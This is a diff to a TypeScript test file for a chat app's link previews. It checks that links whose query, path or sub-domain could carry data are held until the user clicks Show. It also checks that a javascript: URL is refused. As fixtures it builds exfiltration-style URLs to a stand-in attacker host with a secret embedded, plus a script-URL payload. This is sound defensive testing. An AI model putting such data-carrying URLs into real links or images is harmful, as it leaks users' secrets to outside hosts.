@@ -517,7 +517,7 @@ describe("agents show images and maps", () => {
     }
   });
 
-  it("a link's card is read from its page only when the hub decided the link may go out; a held one waits for Show", async () => {
+  it("a link's card is read from its page when the link may go out or carries nothing; one that could carry data waits for Show", async () => {
     const pic = (token: string) => `https://pics.attacker.test/p.png?d=${token}`;
     const card = (url: string) => json("GET", `/api/link-preview?url=${encodeURIComponent(url)}`);
     const say = async (text: string) => {
@@ -559,8 +559,19 @@ describe("agents show images and maps", () => {
       const story = "https://news.example.org/2026/11/29/owls";
       await say(`have you seen ${story}?`);
       expect(await card(story)).toMatchObject({ title: "A page" });
-      // A link the hub never decided gets no fetch; a site that does not answer gets a card with just its name.
-      expect(await card("https://never.example.org/x")).toEqual({ url: "https://never.example.org/x", host: "never.example.org", held: true });
+      // A link the hub never decided (old messages, news, cards) or held is read when its address carries nothing…
+      expect(await card("https://never.example.org/wiki/Owl_(bird)")).toMatchObject({ title: "A page" });
+      expect(fetched).toContain("https://never.example.org/wiki/Owl_(bird)");
+      await say("PICTURE plain");
+      expect(hub.pictures.state(pic("plain"))).toBe("held");
+      expect(await card(pic("plain"))).toMatchObject({ title: "A page" });
+      // …and waits for Show when it could carry data: in its query, path or sub-domain (an address with a user name is refused outright).
+      const before = fetched.length;
+      for (const u of [`https://never.example.org/x?d=${secret}`, `https://never.example.org/${secret}/x`, `https://${secret.toLowerCase()}.never.example.org/`]) {
+        expect(await card(u)).toMatchObject({ held: true });
+      }
+      expect(fetched).toHaveLength(before);
+      // A site that does not answer gets a card with just its name.
       link.mockRejectedValueOnce(new Error("down"));
       expect(await card(story)).toEqual({ url: story, host: "news.example.org" });
       expect((await req("GET", `/api/link-preview?url=${encodeURIComponent("javascript:alert(1)")}`)).status).toBe(400);
